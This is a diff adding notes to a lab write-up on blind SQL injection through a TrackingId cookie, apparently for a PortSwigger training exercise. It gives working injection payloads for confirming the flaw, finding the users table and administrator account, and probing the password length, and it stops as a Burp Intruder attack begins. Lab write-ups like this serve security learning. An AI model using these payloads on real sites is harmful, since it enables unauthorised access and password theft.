@@ -9,17 +9,55 @@ To solve the lab, log in as the administrator user.
 
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/5de5e333-5dfb-4b8a-a348-460f152ba18e)
 
+> Using Burp Suite to intercept and modify the request containing the TrackingId cookie.
+
+> After which we modify the TrackingId cookie as follows and checks whether the Welcome Back message appears as response 
+
+>> TrackingId=(as it is)' AND '1'='1
+
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/59627de4-f093-480c-ba4e-2f361b9a0315)
+
+> After which we modify the TrackingId as follows 
+
+>> TrackingId=(as it is)' AND '1'='2 
+
+> Verifying that the "Welcome back" message does not appear in the response.
 
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/033a8af7-2320-4576-8b59-028cd283e40e)
 
+> Now changing it to 
+
+>> TrackingId=(as it is)' AND (SELECT 'a' FROM users LIMIT 1)='a 
+
+> We can Verify that the condition is true, confirming that there is a table called users.
+
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/00e63f8b-754c-43b0-8384-bca78ce93828)
+
+>> TrackingId=(as it is)' AND (SELECT 'a' FROM users WHERE username='administrator')='a
+
+> We can verify that the condition is true, confirming that there is a user called administrator.
 
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/f7fb94b3-c389-4cd2-9416-6bbf0339b37b)
 
+> To determine how many characters are in the password of the administrator user. To do this, change the value to
+
+>> TrackingId=(as it is)' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a
+
+> This condition should be true, confirming that the password is greater than 1 character in length.
+
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/ff59eeb3-90ed-459c-a15b-e2ab8fcf40c2)
 
+> Now change the value to 25
+
+>> TrackingId=(as it is)' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>25)='a
+
+> This condition should be false, confirming that the password is less than 25 character in length.
+
+> So it is clear that password length is under 25 character lengths.
+
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/cd3809bd-1d90-4aae-9e22-cb8f7684fa3c)
+
+> Now we start the attack. Send the Get request to Intruder and change the payloads as follows according to our need. 
 
 ![image](https://github.com/udayk01/Web-Security/assets/52235763/71ca2878-5445-478e-96c1-7122f904a797)
 
